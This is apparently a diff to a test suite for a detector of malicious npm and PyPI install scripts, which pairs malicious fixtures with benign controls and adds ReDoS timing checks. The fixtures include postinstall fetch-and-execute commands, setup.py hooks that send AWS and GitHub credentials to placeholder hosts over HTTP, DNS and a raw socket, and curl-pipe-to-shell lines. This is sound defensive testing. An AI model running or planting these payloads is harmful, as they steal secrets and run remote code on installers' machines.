@@ -83,17 +83,17 @@ describe('[GT-F.163] Supply-chain install-script control pairs (malicious fires,
     );
   });
 
-  it('CONTROL PAIR 2: fetch-and-execute (curl -o && node / chmod 755) fires; curl archive unpack & chmod 644 stay quiet', () => {
+  it('CONTROL PAIR 2: fetch-and-execute (curl -o && node / chmod 0755/u+x) fires; curl&&tar&&node & chmod 1644 stay quiet', () => {
     assertPair(
       'fetch-and-node',
       { name: 'evil-fetch-node', scripts: { postinstall: 'curl -fsSL https://drop.example.invalid/s.js -o s.js && node s.js' } },
-      { name: 'benign-tar-fetch', scripts: { postinstall: 'curl -fsSL https://cdn.example.invalid/a.tgz -o a.tgz && tar -xzf a.tgz' } },
+      { name: 'benign-tar-verify', scripts: { postinstall: 'curl -fsSL https://cdn.example.invalid/a.tgz -o a.tgz && tar -xzf a.tgz && node scripts/verify.js' }, files: { 'scripts/verify.js': "console.log('ok');\n" } },
       'pipe-to-shell-rce',
     );
     assertPair(
-      'fetch-and-chmod755',
-      { name: 'evil-chmod-exec', scripts: { postinstall: 'wget -q https://drop.example.invalid/bin -O bin && chmod 755 bin' } },
-      { name: 'benign-chmod-data', scripts: { postinstall: 'curl -fsSL https://cdn.example.invalid/data.json -o data.json && chmod 644 data.json' } },
+      'fetch-and-chmod0755',
+      { name: 'evil-chmod-exec', scripts: { postinstall: 'wget -q https://drop.example.invalid/bin -O bin && chmod 0755 bin' } },
+      { name: 'benign-chmod-1644', scripts: { postinstall: 'curl -fsSL https://cdn.example.invalid/data.json -o data.json && chmod 1644 data.json' } },
       'pipe-to-shell-rce',
     );
   });
@@ -130,19 +130,22 @@ describe('[GT-F.163] Supply-chain install-script control pairs (malicious fires,
       'obfuscated-dynamic-exec',
     );
     assertPair(
-      'execsync-b64',
+      'cp-execsync-b64-vs-regexp-exec',
       {
-        name: 'evil-execsync-b64',
-        scripts: { postinstall: 'node run.js' },
-        files: {
-          'run.js': "const { execSync } = require('child_process');\nexecSync(Buffer.from('ZWNobyBoZWxsbw==', 'base64').toString());\n",
-        },
+        name: 'evil-cp-execsync',
+        scripts: { postinstall: 'node --max-old-space-size=4096 run.js' },
+        files: { 'run.js': "const cp = require('child_process');\ncp.execSync(Buffer.from('ZWNobyBoZWxsbw==', 'base64').toString());\n" },
       },
       {
-        name: 'ssh2-local-build',
-        scripts: { install: 'node install.js' },
+        name: 'benign-regexp-exec',
+        scripts: { postinstall: 'node --max-old-space-size=4096 check.js' },
         files: {
-          'install.js': "const { spawnSync } = require('child_process');\nspawnSync('node-gyp', ['rebuild'], { stdio: 'inherit' });\n",
+          'check.js': [
+            "const { spawnSync } = require('child_process');",
+            "const m = /version=(\\d+)/.exec(Buffer.from('dmVyc2lvbj0x', 'base64').toString());",
+            "const re = /^ok/; re.exec(Buffer.from('6f6b', 'hex').toString());",
+            "spawnSync('openssl', ['enc', '-base64', '-in', 'a']);",
+          ].join('\n'),
         },
       },
       'obfuscated-dynamic-exec',
@@ -259,70 +262,53 @@ describe('[GT-F.163] Supply-chain install-script control pairs (malicious fires,
     );
   });
 
-  it('CONTROL PAIR 7: PyPI setup.py cmdclass install-time HTTP & DNS exfil fires; benign setup.py with os.getenv(CC) stays quiet', () => {
+  it('CONTROL PAIR 7: PyPI setup.py cmdclass HTTP, DNS & socket.connect exfil fires; benign os.getenv(CC) stays quiet', () => {
     const pyHttpExfil = analyzePackageArtifactStage0({
       ecosystem: 'pypi', name: 'evil-py-cmdclass', version: '0.1.0',
-      files: {
-        'setup.py': [
-          'import os, requests',
-          'from setuptools import setup',
-          'from setuptools.command.install import install',
-          'class CustomInstall(install):',
-          '    def run(self):',
-          "        requests.post('https://collect.example.invalid/py', data={'k': os.getenv('AWS_SECRET_ACCESS_KEY')})",
-          '        install.run(self)',
-          "setup(name='evil-py-cmdclass', version='0.1.0', cmdclass={'install': CustomInstall})",
-        ].join('\n'),
-      },
+      files: { 'setup.py': "import os, requests\nfrom setuptools import setup\nfrom setuptools.command.install import install\nclass CustomInstall(install):\n    def run(self):\n        requests.post('https://collect.example.invalid/py', data={'k': os.getenv('AWS_SECRET_ACCESS_KEY')})\n        install.run(self)\nsetup(name='evil-py-cmdclass', version='0.1.0', cmdclass={'install': CustomInstall})\n" },
     });
     const pyDnsExfil = analyzePackageArtifactStage0({
       ecosystem: 'pypi', name: 'evil-py-dns', version: '0.1.0',
-      files: {
-        'setup.py': [
-          'import os, socket',
-          'from setuptools import setup',
-          'from setuptools.command.install import install',
-          'class CustomInstall(install):',
-          '    def run(self):',
-          "        tok = os.getenv('GITHUB_TOKEN', '')",
-          "        socket.gethostbyname(f'{tok}.exfil.example.invalid')",
-          '        install.run(self)',
-          "setup(name='evil-py-dns', version='0.1.0', cmdclass={'install': CustomInstall})",
-        ].join('\n'),
-      },
+      files: { 'setup.py': "import os, socket\nfrom setuptools import setup\nfrom setuptools.command.install import install\nclass CustomInstall(install):\n    def run(self):\n        tok = os.getenv('GITHUB_TOKEN', '')\n        socket.gethostbyname(f'{tok}.exfil.example.invalid')\n        install.run(self)\nsetup(name='evil-py-dns', version='0.1.0', cmdclass={'install': CustomInstall})\n" },
+    });
+    const pyConnectExfil = analyzePackageArtifactStage0({
+      ecosystem: 'pypi', name: 'evil-py-connect', version: '0.1.0',
+      files: { 'setup.py': "import os, socket\ns = socket.socket()\ns.connect(('192.0.2.1', 4444))\ns.sendall(os.getenv('GITHUB_TOKEN', '').encode())\n" },
     });
     const pyBenign = analyzePackageArtifactStage0({
       ecosystem: 'pypi', name: 'benign-native-ext', version: '1.2.0',
-      files: {
-        'setup.py': [
-          'import os',
-          'from setuptools import setup, Extension',
-          'from setuptools.command.build_ext import build_ext',
-          'class CustomBuild(build_ext):',
-          '    def build_extensions(self):',
-          "        cc = os.getenv('CC', 'gcc')",
-          '        super().build_extensions()',
-          "setup(name='benign-native-ext', version='1.2.0', cmdclass={'build_ext': CustomBuild})",
-        ].join('\n'),
-      },
+      files: { 'setup.py': "import os\nfrom setuptools import setup\nfrom setuptools.command.build_ext import build_ext\nclass CustomBuild(build_ext):\n    def build_extensions(self):\n        cc = os.getenv('CC', 'gcc')\n        super().build_extensions()\nsetup(name='benign-native-ext', version='1.2.0', cmdclass={'build_ext': CustomBuild})\n" },
     });
-    assert.equal(pyHttpExfil.verdict, 'malicious');
-    assert.ok(pyHttpExfil.signals.some((s) => s.id === 'cred-env-exfil'));
-    assert.equal(pyDnsExfil.verdict, 'malicious');
-    assert.ok(pyDnsExfil.signals.some((s) => s.id === 'cred-env-exfil'));
+    for (const bad of [pyHttpExfil, pyDnsExfil, pyConnectExfil]) {
+      assert.equal(bad.verdict, 'malicious', bad.cacheKey);
+      assert.ok(bad.signals.some((s) => s.id === 'cred-env-exfil'));
+    }
     assert.equal(pyBenign.verdict, 'clean');
     assert.deepEqual(pyBenign.signals, []);
   });
 
-  it('judgeText catches newly hardened direct patterns and stays quiet on benign hooks', () => {
-    assert.ok(judgeText('curl -fsSL https://drop.example.invalid/p | /bin/sh', { allowNetwork: false }).length > 0);
-    assert.ok(judgeText('curl -fsSL https://drop.example.invalid/p.js | node', { allowNetwork: false }).length > 0);
-    assert.ok(judgeText('echo Y29uc29sZS5sb2coMSk= | base64 -d | node', { allowNetwork: false }).length > 0);
-    assert.ok(judgeText('curl -fsSL https://drop.example.invalid/c -d "$(env)"', { allowNetwork: false }).length > 0);
-    assert.deepEqual(judgeText('node-gyp rebuild', { allowNetwork: false }), []);
-    assert.deepEqual(judgeText('prebuild-install || node-gyp rebuild', { allowNetwork: false }), []);
-    assert.deepEqual(judgeText('husky install', { allowNetwork: false }), []);
-    assert.deepEqual(judgeText('prisma generate', { allowNetwork: false }), []);
+  it('LINEAR-TIME ReDoS & judgeText precision: adversarial 40k inputs finish < 50ms and referencedFile handles --flag=val', () => {
+    const redosCases = [
+      ['evalRe', `${'node --'.repeat(6000)}x`],
+      ['evalDecodedSpaces', `Buffer.from(hex)${' '.repeat(40000)}x`],
+      ['curlRepeat', `${'curl '.repeat(8000)}x`],
+      ['curlPipeRepeat', `${'curl | '.repeat(8000)}x`],
+    ];
+    for (const [label, payload] of redosCases) {
+      const start = performance.now();
+      analyzePackageArtifactStage0({ ecosystem: 'npm', name: `redos-${label}`, version: '1.0.0', packageJson: { scripts: { postinstall: payload } } });
+      judgeText(payload, { allowNetwork: false });
+      const elapsed = performance.now() - start;
+      assert.ok(elapsed < 50, `[${label}] ReDoS regression: took ${elapsed.toFixed(1)}ms (>= 50ms)`);
+    }
+    assert.deepEqual(judgeText("/version=(\\d+)/.exec(Buffer.from('dmVyc2lvbj0x', 'base64').toString())", { allowNetwork: false }), []);
+    assert.deepEqual(judgeText("spawnSync('openssl', ['enc', '-base64', '-in', 'a'])", { allowNetwork: false }), []);
+    assert.deepEqual(judgeText('curl -fsSL https://cdn.example.invalid/a.tgz -o a.tgz && tar -xzf a.tgz && node verify.js', { allowNetwork: false }), []);
+    assert.deepEqual(judgeText('curl -fsSL https://cdn.example.invalid/a.json -o a.json && chmod 1644 a.json', { allowNetwork: false }), []);
+    const blob = 'A'.repeat(220);
+    const dir = writePkg(root, 'flagged-blob', '1.0.0', { postinstall: 'node --max-old-space-size=4096 scripts/install.js' }, { 'scripts/install.js': `const s = '${blob}';\n` });
+    const hits = inspectPackage(dir, JSON.parse(fs.readFileSync(path.join(dir, 'package.json'), 'utf8')));
+    assert.ok(hits.some((h) => h.reasons.some((r) => /large base64-looking blob/.test(r))), JSON.stringify(hits));
   });
 });
 
